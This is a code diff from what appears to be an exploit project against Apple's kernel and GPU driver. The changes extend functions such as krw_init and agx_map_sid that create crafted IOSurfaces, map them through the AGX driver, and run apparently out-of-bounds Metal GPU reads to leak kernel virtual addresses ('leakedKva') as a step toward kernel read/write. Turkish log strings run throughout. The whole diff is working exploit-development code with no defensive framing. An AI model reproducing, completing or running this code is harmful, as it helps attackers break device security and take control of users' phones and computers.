@@ -156,9 +156,11 @@ static io_service_t find_agx_service(const char **out_name) {
 static uint64_t agx_map_sid(uint32_t sid,
                             io_connect_t *out_ac,
                             uint64_t *out_span,
+                            uint64_t *out_kva_cand,
                             kern_return_t *out_kr) {
     if (out_ac) *out_ac = 0;
     if (out_span) *out_span = 0;
+    if (out_kva_cand) *out_kva_cand = 0;
     if (out_kr) *out_kr = KERN_FAILURE;
 
     const char *svcName = "none";
@@ -187,16 +189,26 @@ static uint64_t agx_map_sid(uint32_t sid,
 
     size_t osz = 0x1000;
     kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
-    uint64_t w0 = *(uint64_t *)(out_buf + 0x00);
-    uint64_t w1 = *(uint64_t *)(out_buf + 0x08);
-    uint64_t w2 = *(uint64_t *)(out_buf + 0x10);
-    uint64_t w3 = *(uint64_t *)(out_buf + 0x18);
-    uint64_t w4 = *(uint64_t *)(out_buf + 0x20);
-    uint64_t w5 = *(uint64_t *)(out_buf + 0x28);
+    uint64_t words[6] = {
+        *(uint64_t *)(out_buf + 0x00),
+        *(uint64_t *)(out_buf + 0x08),
+        *(uint64_t *)(out_buf + 0x10),
+        *(uint64_t *)(out_buf + 0x18),
+        *(uint64_t *)(out_buf + 0x20),
+        *(uint64_t *)(out_buf + 0x28)
+    };
     observer_log(@"[AGXMap:sid=%u] kr=0x%x osz=0x%zx w=[0x%llx,0x%llx,0x%llx,0x%llx,0x%llx,0x%llx]",
-                 sid, kr, osz, w0, w1, w2, w3, w4, w5);
-    uint64_t ga = w0;
-    uint64_t sp = w5;
+                 sid, kr, osz, words[0], words[1], words[2], words[3], words[4], words[5]);
+
+    for (size_t i = 0; i < 6; i++) {
+        uint64_t c = extract_kva_candidate(words[i]);
+        if (c != 0 && out_kva_cand && *out_kva_cand == 0) {
+            *out_kva_cand = c;
+        }
+    }
+
+    uint64_t ga = words[0];
+    uint64_t sp = words[5];
 
     free(in);
     free(out_buf);
@@ -286,6 +298,10 @@ static bool create_read_pipeline(void) {
 static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *out_ok) {
     if (out_ok) *out_ok = false;
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
+    if (!pp_validate_gpu_offset(delta)) {
+        observer_log(@"Geçersiz/sınır dışı delta engellendi: 0x%llx", (long long)delta);
+        return 0;
+    }
 
     @autoreleasepool {
         id<MTLCommandBuffer> cb = [gQueue commandBuffer];
@@ -312,8 +328,8 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-static void scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
-    if (!buf || !cpuBase || allocSize < sizeof(uint64_t)) return;
+static uint64_t scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
+    if (!buf || !cpuBase || allocSize < sizeof(uint64_t)) return 0;
 
     int64_t rawDeltas[] = {
         0LL,
@@ -326,9 +342,10 @@ static void scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSiz
         (int64_t)(allocSize - sizeof(uint64_t))
     };
 
+    uint64_t leakedKva = 0;
     for (size_t i = 0; i < sizeof(rawDeltas) / sizeof(rawDeltas[0]); i++) {
         int64_t d = rawDeltas[i];
-        if (d < 0 || (size_t)d + sizeof(uint64_t) > allocSize || (d % 8) != 0) {
+        if (d < 0 || (size_t)d + sizeof(uint64_t) > allocSize || !pp_validate_gpu_offset(d)) {
             continue;
         }
 
@@ -337,10 +354,14 @@ static void scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSiz
         uint64_t cpuVal = 0;
         memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
         uint64_t kvaCand = extract_kva_candidate(gpuVal);
+        if (kvaCand != 0 && leakedKva == 0) {
+            leakedKva = kvaCand;
+        }
 
         observer_log(@"[DeltaScan:0x%llx] ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
                      (long long)d, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
     }
+    return leakedKva;
 }
 
 int krw_init(void) {
@@ -391,7 +412,6 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    /* RSS artışını sınırlamak için tek varyant (bpr=4096) test ediliyor */
     int64_t bprCandidates[] = { 4096LL };
     int activeVariantMode = 0;
 
@@ -403,29 +423,53 @@ int krw_init(void) {
     uint64_t chosenSpan = 0;
     size_t chosenAlloc = 0;
     uint64_t foundKva = 0;
+    int fallbackErr = KRW_ERR_F1_SURFACE;
 
     for (size_t i = 0; i < sizeof(bprCandidates) / sizeof(bprCandidates[0]); i++) {
         NSString *xml = build_bpr_xml_variant(bprCandidates[i], activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
-        IOSurfaceRef s = sid ? IOSurfaceLookup(sid) : NULL;
-        void *base = s ? IOSurfaceGetBaseAddress(s) : NULL;
-        size_t alloc = s ? IOSurfaceGetAllocSize(s) : 0;
+        if (!sid) {
+            fallbackErr = KRW_ERR_F1_SURFACE;
+            observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=0 vKr=0x%x",
+                         activeVariantMode, (long long)bprCandidates[i], vKr);
+            continue;
+        }
+
+        IOSurfaceRef s = IOSurfaceLookup(sid);
+        if (!s) {
+            fallbackErr = KRW_ERR_LOOKUP;
+            observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=%u lookup başarısız",
+                         activeVariantMode, (long long)bprCandidates[i], sid);
+            continue;
+        }
+
+        void *base = IOSurfaceGetBaseAddress(s);
+        size_t alloc = IOSurfaceGetAllocSize(s);
+        if (!base || alloc == 0) {
+            fallbackErr = KRW_ERR_BASE_ADDRESS;
+            CFRelease(s);
+            continue;
+        }
 
         io_connect_t ac = 0;
         uint64_t span = 0;
+        uint64_t mapKvaCand = 0;
         kern_return_t mapKr = KERN_FAILURE;
-        uint64_t ga = sid ? agx_map_sid(sid, &ac, &span, &mapKr) : 0;
+        uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
+        if (mapKr != KERN_SUCCESS || ga == 0) {
+            fallbackErr = KRW_ERR_AGX_MAP;
+        }
 
         observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
                      activeVariantMode, (long long)bprCandidates[i], sid, vKr, alloc, ga, span, mapKr);
 
-        uint64_t cand = extract_kva_candidate(ga);
+        uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
         if (cand != 0 && foundKva == 0) {
             foundKva = cand;
         }
 
-        if (!chosenSid && sid && s && base && alloc > 0) {
+        if (!chosenSid) {
             chosenSid = sid;
             chosenSurf = s;
             chosenBuf = [gDev newBufferWithBytesNoCopy:base
@@ -438,13 +482,13 @@ int krw_init(void) {
             chosenAlloc = alloc;
         } else {
             if (ac) IOServiceClose(ac);
-            if (s) CFRelease(s);
+            CFRelease(s);
         }
     }
 
     if (!chosenSid || !chosenSurf) {
         observer_log(@"F1OOB bpr varyant yüzey oluşturulamadı.");
-        return KRW_ERR_SURFACE_CREATE;
+        return fallbackErr;
     }
 
     if (gSurf) CFRelease(gSurf);
@@ -471,7 +515,10 @@ int krw_init(void) {
         observer_log(@"F1OOB rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
                      rdOk ? 1 : 0, gpuVal0, cpuVal0);
 
-        scan_buffer_deltas(gF1Buf, base, chosenAlloc);
+        uint64_t scannedKva = scan_buffer_deltas(gF1Buf, base, chosenAlloc);
+        if (foundKva == 0 && scannedKva != 0) {
+            foundKva = scannedKva;
+        }
     }
 
     if (verify_kernel_va_range(foundKva)) {
